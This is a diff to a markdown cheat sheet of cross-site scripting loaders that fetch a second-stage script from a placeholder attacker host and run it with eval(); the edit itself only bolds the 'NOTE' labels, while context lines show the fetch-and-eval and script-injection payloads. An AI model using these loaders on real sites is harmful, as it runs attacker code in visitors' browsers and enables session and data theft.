@@ -25,7 +25,7 @@ In case the second stage payload is hosted on GitHub (`Content-Type: text/plain`
 * contains:
     * round brackets
     * quote
-* NOTE:
+* **NOTE**:
     * `Access-Control-Allow-Origin` required
 
 ```
@@ -108,7 +108,7 @@ var js=document.createElement('script');js.type='text/javascript';js.src='//ATTA
     * quote
     * equal
     * `eval()`
-* NOTES:
+* **NOTES**:
     * `Access-Control-Allow-Origin` required
     * works with `Content-Type: text/plain`
 
@@ -128,7 +128,7 @@ fetch('//ATTACKER_WS/PATH/JS_PAYLOAD').then(r=>r.text().then(t=>eval(t)));
     * quote
     * space
     * `eval()`
-* NOTES:
+* **NOTES**:
     * `Access-Control-Allow-Origin` required
     * works with `Content-Type: text/plain`
 
@@ -149,7 +149,7 @@ fetch('//ATTACKER_WS/PATH/JS_PAYLOAD').then(function(r){return r.text().then(fun
     * equal
     * space
     * `eval()`
-* NOTES:
+* **NOTES**:
     * `Access-Control-Allow-Origin` required
     * works with `Content-Type: text/plain`
 
